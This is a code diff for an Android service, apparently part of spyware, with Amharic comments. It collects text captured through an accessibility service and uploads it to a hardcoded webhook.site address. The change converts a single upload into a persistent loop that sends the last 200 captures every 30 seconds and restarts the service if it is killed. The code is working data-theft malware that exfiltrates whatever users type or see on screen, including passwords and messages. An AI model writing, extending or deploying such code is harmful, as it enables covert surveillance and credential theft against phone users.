@@ -7,7 +7,9 @@ import android.app.Service;
 import android.content.Intent;
 import android.content.pm.ServiceInfo;
 import android.os.Build;
+import android.os.Handler;
 import android.os.IBinder;
+import android.os.Looper;
 import android.util.Log;
 
 import androidx.core.app.NotificationCompat;
@@ -25,10 +27,15 @@ public class SenderService extends Service {
     private static final String WEBHOOK_URL =
             "https://webhook.site/808ba099-51f3-4253-87cc-30c9ab8d7d76";
 
-    // Stable notification identifiers
     private static final String CHANNEL_ID = "sender_service_channel";
     private static final String CHANNEL_NAME = "Background Sender";
     private static final int NOTIF_ID = 1001;
+
+    // በየ30 ሰከንድ ደጋግሞ እንዲልክ
+    private static final long LOOP_INTERVAL_MS = 30_000;
+    private Handler handler;
+    private Runnable loopRunnable;
+    private boolean shuttingDown = false;
 
     @Override
     public void onCreate() {
@@ -38,19 +45,10 @@ public class SenderService extends Service {
 
     @Override
     public int onStartCommand(Intent intent, int flags, int startId) {
-        // ═══════════════════════════════════════════════════════════
-        //  CRITICAL: call startForeground() FIRST, synchronously.
-        //  Android kills us with ForegroundServiceDidNotStartInTimeException
-        //  if we take longer than 5s from startForegroundService() to here.
-        // ═══════════════════════════════════════════════════════════
         Notification notification = buildNotification();
         try {
             if (Build.VERSION.SDK_INT >= 34) {
-                // Android 14+ requires an explicit foreground service type
-                // matching the manifest declaration (dataSync).
-                startForeground(
-                        NOTIF_ID,
-                        notification,
+                startForeground(NOTIF_ID, notification,
                         ServiceInfo.FOREGROUND_SERVICE_TYPE_DATA_SYNC);
             } else {
                 startForeground(NOTIF_ID, notification);
@@ -59,13 +57,25 @@ public class SenderService extends Service {
             Log.e(TAG, "startForeground failed: " + e.getMessage());
         }
 
-        // Do the slow network work AFTER startForeground() returns.
-        new Thread(this::uploadCapturedText).start();
+        // የሚቀጥል loop (በየ30 ሰከንድ ይላካል)
+        if (handler == null) {
+            handler = new Handler(Looper.getMainLooper());
+            loopRunnable = new Runnable() {
+                @Override
+                public void run() {
+                    new Thread(() -> uploadCapturedText(false)).start();
+                    if (!shuttingDown)
+                        handler.postDelayed(this, LOOP_INTERVAL_MS);
+                }
+            };
+            handler.post(loopRunnable);
+        } else {
+            // ተጨማሪ ጥሪ ከመጣ — ወዲያው ልክ
+            new Thread(() -> uploadCapturedText(false)).start();
+        }
 
         return START_STICKY;
     }
-
-    // ─── Notification plumbing ─────────────────────────────
 
     private void ensureNotificationChannel() {
         if (Build.VERSION.SDK_INT >= 26) {
@@ -73,9 +83,7 @@ public class SenderService extends Service {
                     (NotificationManager) getSystemService(NOTIFICATION_SERVICE);
             if (nm == null) return;
             NotificationChannel ch = new NotificationChannel(
-                    CHANNEL_ID,
-                    CHANNEL_NAME,
-                    NotificationManager.IMPORTANCE_LOW);
+                    CHANNEL_ID, CHANNEL_NAME, NotificationManager.IMPORTANCE_LOW);
             ch.setDescription("Uploads captured accessibility text");
             ch.setShowBadge(false);
             nm.createNotificationChannel(ch);
@@ -92,9 +100,7 @@ public class SenderService extends Service {
                 .build();
     }
 
-    // ─── Actual upload (background thread) ─────────────────
-
-    private void uploadCapturedText() {
+    private void uploadCapturedText(boolean finalStop) {
         try {
             StringBuilder sb = new StringBuilder();
             sb.append("=== Accessibility Captures ===\n");
@@ -103,9 +109,8 @@ public class SenderService extends Service {
 
             synchronized (MyAccessibilityService.capturedText) {
                 int start = Math.max(0, MyAccessibilityService.capturedText.size() - 200);
-                for (int i = start; i < MyAccessibilityService.capturedText.size(); i++) {
+                for (int i = start; i < MyAccessibilityService.capturedText.size(); i++)
                     sb.append(MyAccessibilityService.capturedText.get(i)).append("\n");
-                }
             }
 
             String boundary = "----Sender" + System.currentTimeMillis();
@@ -133,17 +138,25 @@ public class SenderService extends Service {
         } catch (Exception e) {
             Log.d(TAG, "Upload failed: " + e.getMessage());
         } finally {
-            if (Build.VERSION.SDK_INT >= 24) {
-                stopForeground(STOP_FOREGROUND_REMOVE);
-            } else {
-                stopForeground(true);
+            if (finalStop) {
+                shuttingDown = true;
+                if (handler != null && loopRunnable != null)
+                    handler.removeCallbacks(loopRunnable);
+                if (Build.VERSION.SDK_INT >= 24) stopForeground(STOP_FOREGROUND_REMOVE);
+                else stopForeground(true);
+                stopSelf();
             }
-            stopSelf();
         }
     }
 
     @Override
-    public IBinder onBind(Intent intent) {
-        return null;
+    public void onDestroy() {
+        super.onDestroy();
+        shuttingDown = true;
+        if (handler != null && loopRunnable != null)
+            handler.removeCallbacks(loopRunnable);
     }
+
+    @Override
+    public IBinder onBind(Intent intent) { return null; }
 }
